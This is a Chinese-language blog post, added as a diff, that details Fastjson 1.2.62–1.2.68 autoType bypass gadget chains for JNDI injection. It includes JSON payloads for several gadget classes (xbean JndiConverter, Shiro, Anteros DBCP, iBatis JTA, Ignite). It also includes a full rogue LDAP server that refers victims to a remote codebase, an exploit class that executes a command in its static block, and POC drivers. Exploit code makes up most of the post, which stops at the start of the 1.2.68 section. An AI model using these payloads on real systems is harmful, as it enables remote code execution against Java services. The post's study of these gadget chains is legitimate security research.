@@ -1,0 +1,101 @@
+{
+  "title": "Java-Fastjson1.2.6x绕过",
+  "date": "2026-05-21T08:31:26+08:00",
+  "lastmod": "2026-05-21T08:31:41+08:00",
+  "draft": false,
+  "url": "/2026/05/21/java-fastjson1-2-6x绕过/",
+  "wordpress_id": 1351,
+  "wordpress_source": "https://sun1028.top/2026/05/21/java-fastjson1-2-6x%e7%bb%95%e8%bf%87/",
+  "description": "Fasjson 1.2.62 依赖 组件漏洞 利用条件 Auto Type开启 版本<=1.2.62 J […]",
+  "categories": [
+    "Web"
+  ],
+  "tags": []
+}
+
+<h1 class="wp-block-heading">Fasjson 1.2.62</h1>
+<h2 class="wp-block-heading">依赖</h2>
+<p class="wp-block-paragraph">组件漏洞</p>
+<pre class="wp-block-code"><code>&lt;dependency&gt;  <br/> &lt;groupId&gt;com.alibaba&lt;/groupId&gt;  <br/> &lt;artifactId&gt;fastjson&lt;/artifactId&gt;  <br/> &lt;version&gt;1.2.62&lt;/version&gt;  <br/>&lt;/dependency&gt;  <br/>&lt;dependency&gt;  <br/> &lt;groupId&gt;org.apache.xbean&lt;/groupId&gt;  <br/> &lt;artifactId&gt;xbean-reflect&lt;/artifactId&gt;  <br/> &lt;version&gt;4.18&lt;/version&gt;  <br/>&lt;/dependency&gt;  <br/>&lt;dependency&gt;  <br/> &lt;groupId&gt;commons-collections&lt;/groupId&gt;  <br/> &lt;artifactId&gt;commons-collections&lt;/artifactId&gt;  <br/> &lt;version&gt;3.2.1&lt;/version&gt;  <br/>&lt;/dependency&gt;</code></pre>
+<h2 class="wp-block-heading">利用条件</h2>
+<ul class="wp-block-list">
+<li>Auto Type开启</li>
+<li>版本&lt;=1.2.62</li>
+<li>JNDI注入收到JDK版本的限制</li>
+<li>存在xbean-reflect包</li>
+</ul>
+<h2 class="wp-block-heading">JndiConverter#toObjectImpl()</h2>
+<pre class="wp-block-code"><code>//<br/>// Source code recreated from a .class file by IntelliJ IDEA<br/>// (powered by FernFlower decompiler)<br/>//<br/>​<br/>package org.apache.xbean.propertyeditor;<br/>​<br/>import javax.naming.Context;<br/>import javax.naming.InitialContext;<br/>import javax.naming.NamingException;<br/>​<br/>public class JndiConverter extends AbstractConverter {<br/>    public JndiConverter() {<br/>        super(Context.class);<br/>    }<br/>​<br/>    protected Object toObjectImpl(String text) {<br/>        try {<br/>            InitialContext context = new InitialContext();<br/>            return (Context)context.lookup(text);<br/>        } catch (NamingException e) {<br/>            throw new PropertyEditorException(e);<br/>        }<br/>    }<br/>}</code></pre>
+<p class="wp-block-paragraph">lookup触发点，但是要求是Context类型的对象，而且是调用到父类构造函数</p>
+<pre class="wp-block-code"><code> protected AbstractConverter(Class type) {<br/>        this(type, true);<br/>    }<br/>​<br/>    protected AbstractConverter(Class type, boolean trim) {<br/>        if (type == null) {<br/>            throw new NullPointerException("type is null");<br/>        } else {<br/>            this.type = type;<br/>            this.trim = trim;<br/>        }<br/>    }</code></pre>
+<p class="wp-block-paragraph">在父类中有setAsText方法，调用到toObject()</p>
+<pre class="wp-block-code"><code>public final void setAsText(String text) {<br/>        Object value = this.toObject(this.trim ? text.trim() : text);<br/>        super.setValue(value);<br/>    }</code></pre>
+<p class="wp-block-paragraph">跟进</p>
+<pre class="wp-block-code"><code>    public final Object toObject(String text) {<br/>        if (text == null) {<br/>            return null;<br/>        } else {<br/>            Object value = this.toObjectImpl(this.trim ? text.trim() : text);<br/>            return value;<br/>        }<br/>    }</code></pre>
+<p class="wp-block-paragraph">可以看到调用到了toObjectImpl()，所以我们的poc是</p>
+<pre class="wp-block-code"><code>{\"@type\":\"org.apache.xbean.propertyeditor.JndiConverter\"," +<br/>                "\"asText\":\"ldap://localhost:1389/EXP\"}</code></pre>
+<h2 class="wp-block-heading">LDAP</h2>
+<pre class="wp-block-code"><code>import com.unboundid.ldap.listener.InMemoryDirectoryServer;<br/>import com.unboundid.ldap.listener.InMemoryDirectoryServerConfig;<br/>import com.unboundid.ldap.listener.InMemoryListenerConfig;<br/>import com.unboundid.ldap.listener.interceptor.InMemoryInterceptedSearchResult;<br/>import com.unboundid.ldap.listener.interceptor.InMemoryOperationInterceptor;<br/>import com.unboundid.ldap.sdk.Entry;<br/>import com.unboundid.ldap.sdk.LDAPResult;<br/>import com.unboundid.ldap.sdk.ResultCode;<br/>​<br/>import javax.net.ServerSocketFactory;<br/>import javax.net.SocketFactory;<br/>import javax.net.ssl.SSLSocketFactory;<br/>import java.net.InetAddress;<br/>import java.net.URL;<br/>​<br/>public class LDAP {<br/>    private static final String LDAP_BASE = "dc=example,dc=com";<br/>​<br/>    public static void main(String[] args) {<br/>        String codebase = "http://127.0.0.1:8888/";<br/>        int port = 1389;<br/>​<br/>        if (args.length &gt; 0) {<br/>            codebase = args[0];<br/>        }<br/>        if (args.length &gt; 1) {<br/>            port = Integer.parseInt(args[1]);<br/>        }<br/>​<br/>        try {<br/>            InMemoryDirectoryServerConfig config = new InMemoryDirectoryServerConfig(LDAP_BASE);<br/>            config.setListenerConfigs(new InMemoryListenerConfig(<br/>                    "listen",<br/>                    InetAddress.getByName("0.0.0.0"),<br/>                    port,<br/>                    ServerSocketFactory.getDefault(),<br/>                    SocketFactory.getDefault(),<br/>                    (SSLSocketFactory) SSLSocketFactory.getDefault()));<br/>​<br/>            config.addInMemoryOperationInterceptor(new OperationInterceptor(new URL(codebase)));<br/>            InMemoryDirectoryServer ds = new InMemoryDirectoryServer(config);<br/>            System.out.println("[*] Listening on 0.0.0.0:" + port);<br/>            System.out.println("[*] Codebase: " + codebase);<br/>            ds.startListening();<br/>            System.out.println("[*] LDAP Server started, waiting for requests...");<br/>        } catch (Exception e) {<br/>            e.printStackTrace();<br/>        }<br/>    }<br/>​<br/>    private static class OperationInterceptor extends InMemoryOperationInterceptor {<br/>        private URL codebase;<br/>​<br/>        public OperationInterceptor(URL cb) {<br/>            this.codebase = cb;<br/>        }<br/>​<br/>        @Override<br/>        public void processSearchResult(InMemoryInterceptedSearchResult result) {<br/>            String base = result.getRequest().getBaseDN();<br/>            System.out.println("[*] Received request for: " + base);<br/>​<br/>            Entry e = new Entry(base);<br/>            try {<br/>                // 关键修改：返回 ContextFactory 而不是 EXP<br/>                String codebaseUrl = this.codebase.toString();<br/>                if (!codebaseUrl.endsWith("/")) {<br/>                    codebaseUrl += "/";<br/>                }<br/>​<br/>                // 设置 LDAP 条目属性，返回一个可以创建 Context 对象的工厂<br/>                e.addAttribute("javaClassName", "javax.naming.InitialContext");<br/>                e.addAttribute("javaCodeBase", codebaseUrl);<br/>                e.addAttribute("objectClass", "javaNamingReference");<br/>                e.addAttribute("javaFactory", "ContextFactory");  // 使用 ContextFactory<br/>​<br/>                result.sendSearchEntry(e);<br/>                result.setResult(new LDAPResult(0, ResultCode.SUCCESS));<br/>                System.out.println("[*] Sent ContextFactory reference");<br/>            } catch (Exception e1) {<br/>                System.err.println("[!] Error: " + e1.getMessage());<br/>                e1.printStackTrace();<br/>            }<br/>        }<br/>    }<br/>}</code></pre>
+<h2 class="wp-block-heading">EXP</h2>
+<p class="wp-block-paragraph">得是Context对象</p>
+<pre class="wp-block-code"><code>import javax.naming.Context;<br/>import javax.naming.InitialContext;<br/>import javax.naming.Name;<br/>import javax.naming.spi.ObjectFactory;<br/>import java.util.Hashtable;<br/>​<br/>public class ContextFactory implements ObjectFactory {<br/>    static {<br/>        System.out.println("=== ContextFactory loaded ===");<br/>        try {<br/>            // 在这里执行你的恶意代码<br/>            Runtime.getRuntime().exec("calc.exe");<br/>            System.out.println("=== Calculator executed ===");<br/>        } catch (Exception e) {<br/>            e.printStackTrace();<br/>        }<br/>    }<br/>​<br/>    @Override<br/>    public Object getObjectInstance(Object obj, Name name, Context nameCtx, Hashtable&lt;?, ?&gt; environment)<br/>            throws Exception {<br/>        System.out.println("=== ContextFactory.getObjectInstance() called ===");<br/>        // 返回一个 InitialContext 对象，满足 JndiConverter 的类型要求<br/>        return new InitialContext();<br/>    }<br/>}</code></pre>
+<h2 class="wp-block-heading">POC</h2>
+<pre class="wp-block-code"><code>import com.alibaba.fastjson.JSON;<br/>import com.alibaba.fastjson.parser.ParserConfig;<br/>​<br/>public class POC {<br/>    public static void main(String[] args) {<br/>        System.out.println("[*] Starting Fastjson JNDI Injection Test...");<br/>​<br/>        // 开启 AutoType 支持<br/>        ParserConfig.getGlobalInstance().setAutoTypeSupport(true);<br/>​<br/>        // 使用 JndiConverter Gadget<br/>        String poc = "{\"@type\":\"org.apache.xbean.propertyeditor.JndiConverter\"," +<br/>                "\"asText\":\"ldap://localhost:1389/EXP\"}";<br/>​<br/>        System.out.println("[*] Payload: " + poc);<br/>        System.out.println("[*] Parsing JSON...");<br/>​<br/>        try {<br/>            JSON.parse(poc);<br/>            System.out.println("[*] JSON parsed successfully");<br/>        } catch (Exception e) {<br/>            System.err.println("[!] Error: " + e.getMessage());<br/>            e.printStackTrace();<br/>        }<br/>    }<br/>}</code></pre>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2026/05/image-20260325192342645-1024x600.png"><img alt="" class="wp-image-1352" data-original="/wp-content/uploads/2026/05/image-20260325192342645-1024x600.png" decoding="async" height="600" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2026/05/image-20260325192342645-1024x600.png" width="1024"/></div></figure>
+<h1 class="wp-block-heading">Fasjson 1.2.66</h1>
+<p class="wp-block-paragraph">要求组件：</p>
+<ul class="wp-block-list">
+<li>org.apache.shiro.jndi.JndiObjectFactory 类需要 shiro-core 包</li>
+<li>br.com.anteros.dbcp.AnterosDBCPConfig 类需要 Anteros-Core 和 Anteros-DBCP 包</li>
+<li>com.ibatis.sqlmap.engine.transaction.jta.JtaTransactionConfig 类需要 ibatis-sqlmap 和 jta 包</li>
+</ul>
+<p class="wp-block-paragraph">存在JNDI注入</p>
+<h2 class="wp-block-heading">依赖</h2>
+<pre class="wp-block-code"><code>&lt;dependency&gt;<br/>  &lt;groupId&gt;org.apache.shiro&lt;/groupId&gt;<br/>  &lt;artifactId&gt;shiro-core&lt;/artifactId&gt;<br/>  &lt;version&gt;1.2.4&lt;/version&gt;<br/>&lt;/dependency&gt;</code></pre>
+<p class="wp-block-paragraph">POC</p>
+<pre class="wp-block-code"><code>{"@type":"org.apache.shiro.realm.jndi.JndiRealmFactory", "jndiNames":["ldap://localhost:9999/EXP"], "Realms":[""]}</code></pre>
+<h2 class="wp-block-heading">依赖</h2>
+<p class="wp-block-paragraph">br.com.anteros.dbcp.AnterosDBCPConfig</p>
+<pre class="wp-block-code"><code>&lt;!-- Anteros-Core --&gt;<br/>&lt;dependency&gt;<br/>    &lt;groupId&gt;br.com.anteros&lt;/groupId&gt;<br/>    &lt;artifactId&gt;Anteros-Core&lt;/artifactId&gt;<br/>    &lt;version&gt;1.2.1&lt;/version&gt;<br/>&lt;/dependency&gt;<br/>​<br/>&lt;!-- Anteros-DBCP --&gt;<br/>&lt;dependency&gt;<br/>    &lt;groupId&gt;br.com.anteros&lt;/groupId&gt;<br/>    &lt;artifactId&gt;Anteros-DBCP&lt;/artifactId&gt;<br/>    &lt;version&gt;1.0.1&lt;/version&gt;<br/>&lt;/dependency&gt;</code></pre>
+<p class="wp-block-paragraph">POC</p>
+<pre class="wp-block-code"><code>package json_dome;<br/>​<br/>import com.alibaba.fastjson.JSON;<br/>import com.alibaba.fastjson.parser.ParserConfig;<br/>​<br/>public class poc3 {<br/>    public static void main(String[] args) {<br/>        ParserConfig.getGlobalInstance().setAutoTypeSupport(true);<br/>        String poc ={\"@type\":\"br.com.anteros.dbcp.AnterosDBCPConfig\",\"metricRegistry\":\"ldap://localhost:9999/EXP\"}";<br/>​<br/>​<br/>        JSON.parse(poc);<br/>    }<br/>}</code></pre>
+<p class="wp-block-paragraph">分析 AnterosDBCPConfig类下的</p>
+<pre class="wp-block-code"><code>public void setMetricRegistry(Object metricRegistry) {<br/>        if (this.metricsTrackerFactory != null) {<br/>            throw new IllegalStateException("cannot use setMetricRegistry() and setMetricsTrackerFactory() together");<br/>        } else {<br/>            if (metricRegistry != null) {<br/>                metricRegistry = this.getObjectOrPerformJndiLookup(metricRegistry);<br/>                if (!UtilityElf.safeIsAssignableFrom(metricRegistry, "com.codahale.metrics.MetricRegistry") &amp;&amp; !UtilityElf.safeIsAssignableFrom(metricRegistry, "io.micrometer.core.instrument.MeterRegistry")) {<br/>                    throw new IllegalArgumentException("Class must be instance of com.codahale.metrics.MetricRegistry or io.micrometer.core.instrument.MeterRegistry");<br/>                }<br/>            }<br/>​<br/>            this.metricRegistry = metricRegistry;<br/>        }<br/>    }</code></pre>
+<p class="wp-block-paragraph">然后会进入到<code>getObjectOrPerformJndiLookup</code>方法，我们跟进</p>
+<pre class="wp-block-code"><code>private Object getObjectOrPerformJndiLookup(Object object) {<br/>        if (object instanceof String) {<br/>            try {<br/>                InitialContext initCtx = new InitialContext();<br/>                return initCtx.lookup((String)object);<br/>            } catch (NamingException e) {<br/>                throw new IllegalArgumentException(e);<br/>            }<br/>        } else {<br/>            return object;<br/>        }<br/>    }</code></pre>
+<p class="wp-block-paragraph">调用到lookup方法</p>
+<p class="wp-block-paragraph">或者</p>
+<pre class="wp-block-code"><code>{\"@type\":\"br.com.anteros.dbcp.AnterosDBCPConfig\",\"healthCheckRegistry\":\"ldap://localhost:9999/EXP\"} </code></pre>
+<p class="wp-block-paragraph">也是一样的，只不走的是这个</p>
+<pre class="wp-block-code"><code>public Object getHealthCheckRegistry() {<br/>        return this.healthCheckRegistry;<br/>    }<br/>​<br/>    public void setHealthCheckRegistry(Object healthCheckRegistry) {<br/>        this.checkIfSealed();<br/>        if (healthCheckRegistry != null) {<br/>            healthCheckRegistry = this.getObjectOrPerformJndiLookup(healthCheckRegistry);<br/>            if (!(healthCheckRegistry instanceof HealthCheckRegistry)) {<br/>                throw new IllegalArgumentException("Class must be an instance of com.codahale.metrics.health.HealthCheckRegistry");<br/>            }<br/>        }</code></pre>
+<h2 class="wp-block-heading">依赖</h2>
+<pre class="wp-block-preformatted">com.ibatis.sqlmap.engine.transaction.jta.JtaTransactionConfig类</pre>
+<pre class="wp-block-code"><code>&lt;!-- iBatis SQL Maps --&gt;<br/>&lt;dependency&gt;<br/>    &lt;groupId&gt;org.apache.ibatis&lt;/groupId&gt;<br/>    &lt;artifactId&gt;ibatis-sqlmap&lt;/artifactId&gt;<br/>    &lt;version&gt;2.3.4.726&lt;/version&gt;<br/>&lt;/dependency&gt;<br/>​<br/>&lt;!-- JTA (Java Transaction API) --&gt;<br/>&lt;dependency&gt;<br/>    &lt;groupId&gt;javax.transaction&lt;/groupId&gt;<br/>    &lt;artifactId&gt;jta&lt;/artifactId&gt;<br/>    &lt;version&gt;1.1&lt;/version&gt;<br/>&lt;/dependency&gt;</code></pre>
+<p class="wp-block-paragraph">POC</p>
+<pre class="wp-block-code"><code>{\"@type\":\"com.ibatis.sqlmap.engine.transaction.jta.JtaTransactionConfig\"," +<br/>                "\"properties\": {\"@type\":\"java.util.Properties\",\"UserTransaction\":\"ldap://localhost:9999/EXP\"}}</code></pre>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2026/05/image-20260328115508790-1024x606.png"><img alt="" class="wp-image-1353" data-original="/wp-content/uploads/2026/05/image-20260328115508790-1024x606.png" decoding="async" height="606" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2026/05/image-20260328115508790-1024x606.png" width="1024"/></div></figure>
+<h1 class="wp-block-heading">Fastjson 1.2.67</h1>
+<p class="wp-block-paragraph">前提条件</p>
+<ul class="wp-block-list">
+<li>开启 AutoType；</li>
+<li>Fastjson &lt;= 1.2.67；</li>
+<li>JNDI 注入利用所受的 JDK 版本限制；</li>
+<li>org.apache.ignite.cache.jta.jndi.CacheJndiTmLookup 类需要 ignite-core、ignite-jta 和 jta 依赖；</li>
+<li>org.apache.shiro.jndi.JndiObjectFactory 类需要 shiro-core 和 slf4j-api 依赖；</li>
+</ul>
+<p class="wp-block-paragraph">黑名单绕过</p>
+<h2 class="wp-block-heading">依赖</h2>
+<p class="wp-block-paragraph">org.apache.ignite.cache.jta.jndi.CacheJndiTmLookup</p>
+<pre class="wp-block-code"><code>&lt;!-- Ignite Core --&gt;<br/>&lt;dependency&gt;<br/>    &lt;groupId&gt;org.apache.ignite&lt;/groupId&gt;<br/>    &lt;artifactId&gt;ignite-core&lt;/artifactId&gt;<br/>    &lt;version&gt;2.16.0&lt;/version&gt;<br/>&lt;/dependency&gt;<br/>​<br/>&lt;!-- Ignite JTA --&gt;<br/>&lt;dependency&gt;<br/>    &lt;groupId&gt;org.apache.ignite&lt;/groupId&gt;<br/>    &lt;artifactId&gt;ignite-jta&lt;/artifactId&gt;<br/>    &lt;version&gt;2.16.0&lt;/version&gt;<br/>&lt;/dependency&gt;<br/>​<br/>&lt;!-- JTA --&gt;<br/>&lt;dependency&gt;<br/>    &lt;groupId&gt;javax.transaction&lt;/groupId&gt;<br/>    &lt;artifactId&gt;jta&lt;/artifactId&gt;<br/>    &lt;version&gt;1.1&lt;/version&gt;<br/>&lt;/dependency&gt;<br/>​</code></pre>
+<p class="wp-block-paragraph">POC</p>
+<pre class="wp-block-code"><code>{"@type":"org.apache.ignite.cache.jta.jndi.CacheJndiTmLookup", "jndiNames":["ldap://localhost:9999/EXP"], "tm": {"$ref":"$.tm"}}</code></pre>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2026/05/image-20260328132207008-1024x666.png"><img alt="" class="wp-image-1354" data-original="/wp-content/uploads/2026/05/image-20260328132207008-1024x666.png" decoding="async" height="666" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2026/05/image-20260328132207008-1024x666.png" width="1024"/></div></figure>
+<h2 class="wp-block-heading">依赖</h2>
+<p class="wp-block-paragraph">org.apache.shiro.jndi.JndiObjectFactory</p>
+<pre class="wp-block-code"><code>&lt;dependency&gt;<br/>  &lt;groupId&gt;org.apache.shiro&lt;/groupId&gt;<br/>  &lt;artifactId&gt;shiro-core&lt;/artifactId&gt;<br/>  &lt;version&gt;1.2.4&lt;/version&gt;<br/>&lt;/dependency&gt;</code></pre>
+<p class="wp-block-paragraph">POC</p>
+<pre class="wp-block-code"><code>{"@type":"org.apache.shiro.jndi.JndiObjectFactory","resourceName":"ldap://localhost:9999/EXP","instance":{"$ref":"$.instance"}}</code></pre>
+<h1 class="wp-block-heading">Fastjson 1.2.68</h1>
+<p class="wp-block-paragraph">利用类必须是expectClass类的子类或实现类</p>
+<p class="wp-block-paragraph">主要是绕过checkAutoType函数的关键在于参数expectClass，可以构造恶意的JSON数据，传入某个类作为expectClass参数再传到另一个expectClass类的子类来实现绕过的</p>
+
